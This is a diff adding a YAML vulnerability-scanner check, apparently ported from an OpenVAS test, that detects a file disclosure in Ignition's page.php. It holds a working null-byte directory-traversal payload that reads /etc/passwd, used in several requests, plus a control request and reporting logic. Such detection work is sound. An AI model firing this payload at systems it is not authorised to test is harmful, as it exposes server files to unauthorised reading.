@@ -1,0 +1,118 @@
+# Ignition <= 1.3 page.php page parameter file disclosure (no CVE)
+#
+# page.php builds an include path from the page parameter, so page.php?page=../../../../etc/passwd%00 (null byte
+# ends the added suffix) shows /etc/passwd.
+#
+# Detection (QoD 75): page.php must answer 200, and the traversal to /etc/passwd must return a passwd entry.
+# Control: the same request for a file that cannot exist must not, so catch-all servers are not reported.
+#
+# Ported from OpenVAS/Greenbone NVT 2011/gb_ignition_45624.nasl (GPL-2.0-only). Improvement over the NVT:
+# nonexistent-file control.
+uid: 7df0ce3d-0c5b-4cfd-bdb6-d0f76639588d
+name: "Ignition page.php page parameter local file disclosure"
+description: |
+  Ignition 1.3 and earlier uses the page parameter of page.php as part of a file path without sanitising it, which
+  lets anyone read local files with a directory traversal.
+
+  This check requests page.php under /ignition and the web root, then sets page to a traversal to /etc/passwd ended
+  by a null byte and reports the application when the reply holds a passwd entry. The same request for a file that
+  cannot exist must not return one, so catch-all servers are not reported.
+cves: []
+severity: high
+category: file-read
+confidence_base: 0.30
+tags: [ignition, lfi, php]
+services: [http, https]
+author: noctis
+version: "1.0.0"
+
+steps:
+  - id: gen
+    action: script
+    code: |
+      #{ ctl: "noctis" + rand_hex(6) }
+    store_as: g
+
+  - id: init-page
+    action: set_var
+    var_name: page
+    var_value: {status: 0, body: ""}
+
+  - id: init-r
+    action: set_var
+    var_name: r
+    var_value: {status: 0, body: ""}
+
+  - id: init-ctl
+    action: set_var
+    var_name: ctl
+    var_value: {status: 0, body: ""}
+
+  - id: probe-dir
+    action: set_var
+    var_name: dir
+    var_value: ""
+    loop:
+      var: dir
+      over: ["/ignition", ""]
+
+  - id: page
+    action: http_request
+    method: GET
+    port: "{{port}}"
+    path: "{{dir}}/page.php"
+    tls_insecure: true
+    follow_redirects: false
+    timeout_secs: 15
+    store_as: page
+
+  - id: probe
+    action: http_request
+    method: GET
+    port: "{{port}}"
+    condition: "page.status == 200"
+    path: "{{dir}}/page.php?page=../../../../../../../../../../../../../../../../../../../../../../../../../../../etc/passwd%00"
+    tls_insecure: true
+    follow_redirects: false
+    timeout_secs: 15
+    store_as: r
+
+  - id: gate
+    action: script
+    code: |
+      let b = if type_of(r.body) == "string" { r.body } else { "" };
+      #{ ok: page.status == 200 && r.status == 200 && ereg("root:.*:0:[01]:", b) }
+    store_as: m
+
+  - id: control
+    action: http_request
+    method: GET
+    port: "{{port}}"
+    condition: "m.ok"
+    path: "{{dir}}/page.php?page=../../../../../../../../../../../../../../../../../../../../../../../../../../../etc/{{g.ctl}}%00"
+    tls_insecure: true
+    follow_redirects: false
+    timeout_secs: 15
+    store_as: ctl
+
+  - id: verdict
+    action: script
+    code: |
+      let b = if type_of(ctl.body) == "string" { ctl.body } else { "" };
+      #{ ok: m.ok && ctl.status > 0 && !ereg("root:.*:0:[01]:", b) }
+    store_as: v
+
+  - id: report
+    action: match
+    source: v.ok
+    pattern: "^true$"
+    condition: "v.ok"
+    on_match:
+      finding:
+        title: "Ignition page.php page parameter local file disclosure"
+        description: "The page parameter of page.php with a traversal to /etc/passwd returned a passwd entry, while the same request for a file that does not exist did not."
+        remediation: "Replace Ignition, which has no vendor fix, or block direct access to page.php for untrusted clients."
+        confidence_delta: 0.45
+        qod: 75
+        evidence: "GET {{dir}}/page.php?page=../../../../../../../../../../../../../../../../../../../../../../../../../../../etc/passwd%00 included the file"
+      stop: true
